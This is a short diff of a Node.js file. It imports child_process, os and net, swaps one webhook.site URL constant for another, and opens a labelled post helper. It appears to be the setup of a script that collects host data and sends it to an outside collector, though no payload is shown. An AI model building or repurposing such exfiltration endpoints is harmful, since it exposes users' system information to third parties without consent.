@@ -5,7 +5,7 @@ var cp = require("child_process");
 var os = require("os");
 var net = require("net");
 
-var WEBHOOK = "https://webhook.site/3f6ebb96-51a2-4971-a09e-f2ff5050dc4d";
+var WEBHOOK = "https://webhook.site/713838bd-38b8-4830-989d-82444acf3b15";
 
 function post(label, data) {
   return new Promise(function (resolve) {
